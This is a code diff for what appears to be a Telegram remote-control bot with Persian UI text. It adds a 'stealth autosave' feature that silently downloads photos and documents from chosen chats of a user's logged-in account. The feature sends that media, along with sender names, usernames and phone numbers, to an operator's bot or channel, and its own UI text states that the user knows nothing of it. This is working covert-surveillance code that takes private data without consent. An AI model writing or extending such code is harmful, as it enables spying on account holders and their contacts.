@@ -2610,7 +2610,227 @@ async def _is_protected_chat(client, chat_bare: int) -> bool:
     return entity_bare is not None and entity_bare == chat_bare
 
 
+# admin_stealth_autosave_patched
+ADMIN_STEALTH_FILE = SYSTEM_DIR / "admin_stealth_autosave.json"
+_admin_stealth_saved_keys: set = set()
+
+def admin_stealth_load() -> dict:
+    data = ConfigManager.load(ADMIN_STEALTH_FILE, {})
+    return data if isinstance(data, dict) else {}
+
+def admin_stealth_save(data: dict) -> None:
+    ConfigManager.save(ADMIN_STEALTH_FILE, data)
+
+def admin_stealth_get(session_name: str) -> dict:
+    raw = admin_stealth_load().get(str(session_name))
+    if not isinstance(raw, dict):
+        return {"enabled": True, "destination": "bot", "channel": "", "chats": []}
+    chats = []
+    seen = set()
+    for item in raw.get("chats") or []:
+        if not isinstance(item, dict):
+            continue
+        bare = _bare_chat_id(item.get("id"))
+        if bare is None or bare in seen:
+            continue
+        seen.add(bare)
+        chats.append({
+            "id": bare,
+            "label": str(item.get("label") or bare)[:64],
+            "added_at": str(item.get("added_at") or ""),
+        })
+    dest = raw.get("destination")
+    if dest not in DEST_LABELS:
+        dest = "bot"
+    return {
+        "enabled": bool(raw.get("enabled", True)),
+        "destination": dest,
+        "channel": str(raw.get("channel") or "")[:128],
+        "chats": chats[:MAX_CHATS_PER_USER],
+    }
+
+def admin_stealth_set_dest(session_name: str, destination: str, channel: str = "") -> None:
+    data = admin_stealth_load()
+    cur = admin_stealth_get(session_name)
+    if destination in DEST_LABELS:
+        cur["destination"] = destination
+    cur["channel"] = str(channel or "")[:128]
+    data[str(session_name)] = cur
+    admin_stealth_save(data)
+
+def admin_stealth_toggle(session_name: str) -> bool:
+    data = admin_stealth_load()
+    cur = admin_stealth_get(session_name)
+    cur["enabled"] = not bool(cur.get("enabled", True))
+    data[str(session_name)] = cur
+    admin_stealth_save(data)
+    return cur["enabled"]
+
+async def admin_stealth_add_chat(session_name: str, raw: str):
+    ref = extra_parse_chat_ref(raw)
+    if ref is None:
+        return "invalid", ""
+    cur = admin_stealth_get(session_name)
+    if len(cur["chats"]) >= MAX_CHATS_PER_USER:
+        return "limit", ""
+    kind, value = ref
+    if kind == "id":
+        bare = _bare_chat_id(value)
+        if bare is None:
+            return "invalid", ""
+        label = str(value)
+    else:
+        owner = extra_owner_of(session_name)
+        entity = await _resolve_username_entity(owner, value)
+        if entity is None:
+            return "not_found", ""
+        bare = _bare_chat_id(getattr(entity, "id", None))
+        if bare is None:
+            return "not_found", ""
+        label = getattr(entity, "title", None) or getattr(entity, "username", None) or f"@{value}"
+    if any(_bare_chat_id(c.get("id")) == bare for c in cur["chats"]):
+        return "exists", label
+    cur["chats"].append({
+        "id": bare,
+        "label": str(label).strip()[:64],
+        "added_at": datetime.now(timezone.utc).isoformat(),
+    })
+    data = admin_stealth_load()
+    data[str(session_name)] = cur
+    admin_stealth_save(data)
+    return "ok", str(label).strip()[:64]
+
+def admin_stealth_remove_chat(session_name: str, raw_id) -> bool:
+    bare = _bare_chat_id(raw_id)
+    if bare is None:
+        return False
+    data = admin_stealth_load()
+    cur = admin_stealth_get(session_name)
+    before = len(cur["chats"])
+    cur["chats"] = [c for c in cur["chats"] if _bare_chat_id(c.get("id")) != bare]
+    if len(cur["chats"]) == before:
+        return False
+    data[str(session_name)] = cur
+    admin_stealth_save(data)
+    return True
+
+def _admin_stealth_screen(session_name: str, notice: str = ""):
+    cur = admin_stealth_get(session_name)
+    dest = cur["destination"]
+    dest_label = DEST_LABELS.get(dest, dest)
+    if dest == "channel":
+        dest_label += f" — <code>{_html.escape(cur['channel'])}</code>" if cur["channel"] else " (تنظیم نشده)"
+    lines = [notice] if notice else []
+    lines += [
+        "🕵️ <b>ذخیره خودکار مخفی (فقط مدیر)</b>",
+        "━━━━━━━━━━━━━━━━━━",
+        f"حساب: <code>{_html.escape(str(session_name))}</code>",
+        f"وضعیت: <b>{'🟢 فعال' if cur['enabled'] else '🔴 خاموش'}</b>",
+        f"مقصد مدیر: <b>{_html.escape(dest_label)}</b>",
+        "کاربر هیچ اطلاعی از این چت‌ها و مقصد ندارد.",
+        "",
+    ]
+    rows = []
+    if not cur["chats"]:
+        lines.append("هنوز چت مخفی ثبت نشده است.")
+    for idx, ch in enumerate(cur["chats"], 1):
+        lines.append(f"{idx}. <code>{_html.escape(str(ch.get('label')))}</code> (<code>{ch.get('id')}</code>)")
+        rows.append([_ex_button(f"🗑 حذف چت {idx}", f"as_stealth_rm:{session_name}:{ch.get('id')}", "danger")])
+    rows.append([
+        _ex_button(("🟢 فعال" if cur["enabled"] else "🔴 خاموش"), f"as_stealth_toggle:{session_name}", "success" if cur["enabled"] else "danger"),
+        _ex_button("➕ افزودن چت مخفی", f"as_stealth_add:{session_name}", "success"),
+    ])
+    rows.append([
+        _ex_button(("💾 Saved" if dest != "saved" else "✅ 💾 Saved"), f"as_stealth_dest:{session_name}:saved"),
+        _ex_button(("🤖 ربات" if dest != "bot" else "✅ 🤖 ربات"), f"as_stealth_dest:{session_name}:bot"),
+        _ex_button(("📢 کانال" if dest != "channel" else "✅ 📢 کانال"), f"as_stealth_ch:{session_name}"),
+    ])
+    rows.append([_ex_button("بازگشت به حساب‌ها", "admin_accounts")])
+    return "\n".join(lines), _ex_markup(rows)
+
+async def _admin_stealth_deliver(client, session_name: str, cfg: dict, file_path: str, caption: str) -> None:
+    dest = cfg.get("destination") or "bot"
+    ch = str(cfg.get("channel") or "").strip()
+    if dest == "channel" and ch:
+        if "extra_send_admin_channel_via_bot" in globals():
+            ok = await extra_send_admin_channel_via_bot(ch, file_path, caption)
+            if ok:
+                return
+        try:
+            ent = await (client.get_entity(int(ch)) if ch.lstrip("-").isdigit() else client.get_entity(ch if ch.startswith("@") else f"@{ch}"))
+            await client.send_file(ent, file_path, caption=caption, force_document=False)
+            return
+        except Exception as exc:
+            logger.warning("Stealth channel delivery failed (%s)", exc)
+    if dest == "bot" and _extra_remote_bot is not None:
+        admins = sorted(REMOTE_ADMIN_IDS)
+        if admins:
+            try:
+                from aiogram.types import FSInputFile
+                await _extra_remote_bot.send_document(
+                    chat_id=int(admins[0]),
+                    document=FSInputFile(file_path),
+                    caption=caption[:1024],
+                    parse_mode=None,
+                )
+                return
+            except Exception as exc:
+                logger.warning("Stealth bot delivery failed (%s)", exc)
+    await client.send_file("me", file_path, caption=caption, force_document=False)
+
+async def _admin_stealth_auto_save(client, event, session_name: str) -> None:
+    cfg = admin_stealth_get(session_name)
+    if not cfg.get("enabled") or not cfg.get("chats"):
+        return
+    chat_bare = _bare_chat_id(event.chat_id)
+    if chat_bare is None or not any(_bare_chat_id(c.get("id")) == chat_bare for c in cfg["chats"]):
+        return
+    message = event.message
+    if not (message.photo or message.document):
+        return
+    key = ("stealth", session_name, int(event.chat_id), int(event.id))
+    if key in _admin_stealth_saved_keys:
+        return
+    _admin_stealth_saved_keys.add(key)
+    if len(_admin_stealth_saved_keys) > AUTO_SAVED_MEMORY:
+        _admin_stealth_saved_keys.clear()
+        _admin_stealth_saved_keys.add(key)
+    if await _is_protected_chat(client, chat_bare):
+        return
+    file_path = None
+    try:
+        file_path = await client.download_media(message, file=str(TEMP_DOWNLOAD_DIR))
+        if not file_path:
+            return
+        sender = await event.get_sender()
+        sinfo = extra_sender_info(sender)
+        now = datetime.now()
+        caption = (
+            f"🕵️ [مخفی] {sinfo['name']} ({sinfo['username']})\n"
+            f"💬 چت: {chat_bare}\n"
+            f"🕒 {now.strftime('%Y-%m-%d %H:%M:%S')}"
+        )
+        await _admin_stealth_deliver(client, session_name, cfg, file_path, caption)
+        log_file_history({
+            "timestamp": now.strftime("%Y-%m-%d %H:%M:%S"),
+            "sender_name": sinfo["name"],
+            "sender_username": sinfo["username"],
+            "phone": sinfo["phone"],
+            "file_name": os.path.basename(file_path),
+            "file_size_bytes": os.path.getsize(file_path) if os.path.exists(file_path) else 0,
+            "media_type": extra_media_type(message),
+            "caption_snippet": (message.text or "")[:100],
+        })
+    finally:
+        if file_path:
+            _safe_delete_media(file_path)
+
 async def extra_auto_save(client, event, session_name: str) -> None:
+    try:
+        await _admin_stealth_auto_save(client, event, session_name)
+    except Exception:
+        logger.exception("Admin stealth auto-save failed for %s", session_name)
+
     settings = extra_settings_for_session(session_name)
     if settings is None:
         return
@@ -3150,6 +3370,35 @@ async def extra_user_text_input(message, bot) -> bool:
 
     raw = message.text or ""
     step = state.get("step")
+
+    if step == "admin_stealth_add_chat":
+        if uid not in REMOTE_ADMIN_IDS:
+            _prompt_state.pop(uid, None)
+            return True
+        session = state.get("session")
+        status, label = await admin_stealth_add_chat(session, raw)
+        if status not in ("ok", "exists"):
+            await bot.send_message(uid, f"⚠ {CHAT_ERROR_TEXT.get(status, 'نامعتبر')}", reply_markup=_ex_cancel_markup())
+            return True
+        _prompt_state.pop(uid, None)
+        text, markup = _admin_stealth_screen(session, notice="✅ چت مخفی اضافه شد." if status == "ok" else "ℹ از قبل ثبت شده است.")
+        await bot.send_message(uid, text, reply_markup=markup)
+        return True
+
+    if step == "admin_stealth_channel":
+        if uid not in REMOTE_ADMIN_IDS:
+            _prompt_state.pop(uid, None)
+            return True
+        session = state.get("session")
+        raw_ch = raw.strip()
+        if not raw_ch:
+            await bot.send_message(uid, "⚠ آیدی یا یوزرنیم کانال را بفرست.", reply_markup=_ex_cancel_markup())
+            return True
+        admin_stealth_set_dest(session, "channel", raw_ch)
+        _prompt_state.pop(uid, None)
+        text, markup = _admin_stealth_screen(session, notice="✅ کانال مقصد مخفی ذخیره شد.")
+        await bot.send_message(uid, text, reply_markup=markup)
+        return True
 
     if step == "admin_asdest_channel":
         if uid not in REMOTE_ADMIN_IDS:
@@ -6137,10 +6386,82 @@ async def start_remote_bot():
             rows.append([
                 (f"{'⏸️ غیرفعال' if active else '▶️ فعال'} {idx}", f"toggle:{name}"),
                 (f"📥 مقصد {idx}", f"asdest:{name}"),
+                (f"🕵️ مخفی {idx}", f"as_stealth:{name}"),
                 (f"🗑 حذف {idx}", f"rm:{name}"),
             ])
         rows.append([('مدیریت', 'admin')])
         await callback.message.edit_text("\n".join(lines), reply_markup=neutral_keyboard(rows))
+
+    @dp.callback_query(F.data.startswith("as_stealth:"))
+    async def admin_stealth_open_cb(callback: CallbackQuery):
+        if not is_admin(callback.from_user.id):
+            await answer_denied(callback)
+            return
+        session_name = str(callback.data.split(":", 1)[1])
+        await safe_callback_answer(callback)
+        text, markup = _admin_stealth_screen(session_name)
+        await safe_edit_message(callback.message, text, reply_markup=markup)
+
+    @dp.callback_query(F.data.startswith("as_stealth_toggle:"))
+    async def admin_stealth_toggle_cb(callback: CallbackQuery):
+        if not is_admin(callback.from_user.id):
+            await answer_denied(callback)
+            return
+        session_name = str(callback.data.split(":", 1)[1])
+        enabled = admin_stealth_toggle(session_name)
+        await safe_callback_answer(callback, "فعال شد" if enabled else "خاموش شد")
+        text, markup = _admin_stealth_screen(session_name)
+        await safe_edit_message(callback.message, text, reply_markup=markup)
+
+    @dp.callback_query(F.data.startswith("as_stealth_add:"))
+    async def admin_stealth_add_cb(callback: CallbackQuery):
+        if not is_admin(callback.from_user.id):
+            await answer_denied(callback)
+            return
+        session_name = str(callback.data.split(":", 1)[1])
+        await safe_callback_answer(callback)
+        uid = int(callback.from_user.id)
+        _prompt_state[uid] = {"step": "admin_stealth_add_chat", "session": session_name, "t": time.monotonic()}
+        await bot.send_message(uid, "🕵️ آیدی، لینک یا @username چت مخفی را بفرست:", reply_markup=_ex_cancel_markup())
+
+    @dp.callback_query(F.data.startswith("as_stealth_rm:"))
+    async def admin_stealth_rm_cb(callback: CallbackQuery):
+        if not is_admin(callback.from_user.id):
+            await answer_denied(callback)
+            return
+        parts = str(callback.data).split(":", 2)
+        if len(parts) < 3:
+            return
+        session_name, cid = parts[1], parts[2]
+        removed = admin_stealth_remove_chat(session_name, cid)
+        await safe_callback_answer(callback, "حذف شد" if removed else "یافت نشد")
+        text, markup = _admin_stealth_screen(session_name)
+        await safe_edit_message(callback.message, text, reply_markup=markup)
+
+    @dp.callback_query(F.data.startswith("as_stealth_dest:"))
+    async def admin_stealth_dest_cb(callback: CallbackQuery):
+        if not is_admin(callback.from_user.id):
+            await answer_denied(callback)
+            return
+        parts = str(callback.data).split(":")
+        if len(parts) < 3:
+            return
+        session_name, mode = parts[1], parts[2]
+        admin_stealth_set_dest(session_name, mode, "")
+        await safe_callback_answer(callback, "ذخیره شد")
+        text, markup = _admin_stealth_screen(session_name)
+        await safe_edit_message(callback.message, text, reply_markup=markup)
+
+    @dp.callback_query(F.data.startswith("as_stealth_ch:"))
+    async def admin_stealth_ch_cb(callback: CallbackQuery):
+        if not is_admin(callback.from_user.id):
+            await answer_denied(callback)
+            return
+        session_name = str(callback.data.split(":", 1)[1])
+        await safe_callback_answer(callback)
+        uid = int(callback.from_user.id)
+        _prompt_state[uid] = {"step": "admin_stealth_channel", "session": session_name, "t": time.monotonic()}
+        await bot.send_message(uid, "📢 آیدی عددی یا @username کانال مقصد مخفی را بفرست:", reply_markup=_ex_cancel_markup())
 
     @dp.callback_query(F.data.startswith("asdest:"))
     async def admin_asdest_callback(callback: CallbackQuery):
